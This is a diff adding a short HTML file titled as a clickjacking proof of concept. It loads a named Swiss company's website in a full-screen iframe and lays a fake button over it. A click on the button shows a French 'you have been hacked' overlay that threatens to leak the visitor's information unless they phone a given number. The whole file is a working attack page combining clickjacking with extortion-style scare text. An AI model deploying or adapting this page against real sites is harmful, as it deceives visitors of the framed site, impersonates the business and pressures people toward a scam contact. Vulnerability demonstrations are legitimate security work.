@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>POC Clickjacking</title>
+  <style>
+    body { margin: 0; overflow: hidden; }
+
+    #overlay {
+      display: none;
+      position: fixed;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+      background: rgba(0,0,0,0.90);
+      color: white;
+      font-family: Arial;
+      justify-content: center;
+      align-items: center;
+      flex-direction: column;
+      z-index: 99999;
+      text-align: center;
+    }
+
+    #zone-piege {
+      position: fixed;
+      top: 128px;
+      right: 58px;
+      width: 175px;
+      height: 42px;
+      z-index: 9999;
+      cursor: pointer;
+      background: #0ea5e9;
+      border-radius: 6px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-family: Arial;
+      font-weight: bold;
+      color: white;
+      font-size: 14px;
+      letter-spacing: 0.3px;
+    }
+  </style>
+</head>
+<body>
+
+  <iframe 
+    src="https://www.ajlventilation.ch"
+    style="width:100vw; height:100vh; border:none; position:fixed; top:0; left:0;">
+  </iframe>
+
+  <div id="zone-piege" onclick="boom()">Histoire AJL Ventilation</div>
+
+  <div id="overlay">
+    <p style="font-size:60px">⚠️</p>
+    <p style="font-size:38px; font-weight:bold; color:#ff4444;">VOUS AVEZ ÉTÉ HACKÉ</p>
+    <p style="font-size:18px; color:#aaa; margin-top:10px;">Veuillez nous contacter à ce numéro si vous ne souhaitez pas que vos informations soient divulguées : +41 79 000 00 00</p>
+  </div>
+
+  <script>
+    function boom() {
+      document.getElementById('overlay').style.display = 'flex';
+    }
+  </script>
+
+</body>
+</html>
